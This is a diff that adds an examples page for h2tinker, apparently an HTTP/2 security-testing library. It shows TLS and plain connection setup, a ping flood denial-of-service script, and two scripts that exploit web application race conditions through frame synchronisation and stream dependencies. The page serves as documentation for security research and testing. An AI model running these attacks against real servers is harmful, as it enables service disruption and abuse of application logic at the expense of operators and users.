@@ -1,1 +1,158 @@
-Examples
+=== Set up a HTTP/2 connection with TLS
+[source,python]
+----
+import h2tinker as h2
+
+conn = h2.H2TLSConnection()
+conn.setup('example.com')
+----
+
+
+=== Set up a plain HTTP/2 connection (h2c)
+[source,python]
+----
+import h2tinker as h2
+
+conn = h2.H2PlainConnection()
+conn.setup('example.com')
+----
+
+
+=== Sending scapy frames
+[source,python]
+----
+import h2tinker as h2
+import scapy.contrib.http2 as scapy
+
+# ...
+# Connection setup omitted
+# ...
+
+# Scapy-generated frames can be sent directly
+scapy_ping = scapy.H2Frame() / scapy.H2PingFrame('13371337')
+conn.send_frames(scapy_ping)
+
+# Remain listening for the ping response
+conn.infinite_read_loop()
+----
+
+
+=== Ping flood attack
+[source,python]
+----
+import h2tinker as h2
+
+# ...
+# Connection setup omitted
+# ...
+
+# Create 1000 ping frames to dump into the socket at once
+pings = [h2.create_ping_frame() for _ in range(1000)]
+
+# Send 1000 * 1000 PINGs
+for _ in range(1000):
+    conn.send_frames(*pings)
+
+print('Done sending')
+
+# Keep the connection open to force the server to respond
+conn.infinite_read_loop()
+----
+
+
+
+
+== Exploiting web app race conditions with HTTP/2
+
+=== Last frame synchronisation method
+[source,python]
+----
+import h2tinker as h2
+import time
+import scapy.contrib.http2 as scapy
+
+# ...
+# Connection setup omitted
+# ...
+
+# We gather the final DATA frames here
+final_frames = []
+
+# Generate 10 valid client stream IDs
+for i in h2.gen_stream_ids(10):
+
+    # Create request frames for POST /race
+    req = conn.create_request_frames('POST', '/race', i)
+    # Remove END_STREAM flag from HEADERS frame which is always first
+    req.frames[0].flags.remove('ES')
+    # Send the request frames
+    conn.send_frames(req)
+    # Create the final DATA frame using scapy and store it
+    final_frames.append(scapy.H2Frame(flags={'ES'}, stream_id=i) / scapy.H2DataFrame())
+
+# Sleep a little to make sure previous frames have been delivered
+time.sleep(5)
+# Send the final frames to complete the requests
+conn.send_frames(*final_frames)
+
+# Remain listening on the connection
+conn.infinite_read_loop()
+----
+
+
+=== Dependant streams method
+[source,python]
+----
+import h2tinker as h2
+
+# ...
+# Connection setup omitted
+# ...
+
+# Generate enough stream IDs
+sids = h2.gen_stream_ids(20)
+# 10 IDs will be used for the dependency chain
+chain_sids = sids[:10]
+# 10 IDs will be used for the concurrent race requests
+race_sids = sids[10:]
+
+# Here we gather the dep chain requests
+dep_chain_reqs = []
+# THis is the root of the chain, it doesn't depend on any request
+root_req = conn.create_request_frames('POST', '/long', chain_sids[0])
+dep_chain_reqs.append(root_req)
+
+for i in range(len(chain_sids) - 1):
+    # Stream ID of the previous link in the chain on which this request will depend
+    prev_sid = chain_sids[i]
+    # Stream ID of this request
+    current_sid = chain_sids[i + 1]
+    # Create the next link in the chain
+    dep_req = conn.create_dependant_request_frames('POST', '/long', stream_id=current_sid, dependency_stream_id=prev_sid)
+    dep_chain_reqs.append(dep_req)
+
+# The last link in the chain on which all race requests will depend
+end_of_chain_sid = chain_sids[-1]
+
+# Create and gather the concurrent race requests 
+race_reqs = []
+for sid in race_sids:
+    race_req = conn.create_dependant_request_frames('POST', '/race', stream_id=sid, dependency_stream_id=end_of_chain_sid)
+    race_reqs.append(race_req)
+
+# First send the requests that create the dependency chain
+conn.send_frames(*dep_chain_reqs)
+# Finally, send the race requests that should get executed concurrently after the chain has completed 
+conn.send_frames(*race_reqs)
+
+# Keep the connection open
+conn.infinite_read_loop()
+----
+
+
+
+
+
+
+
+
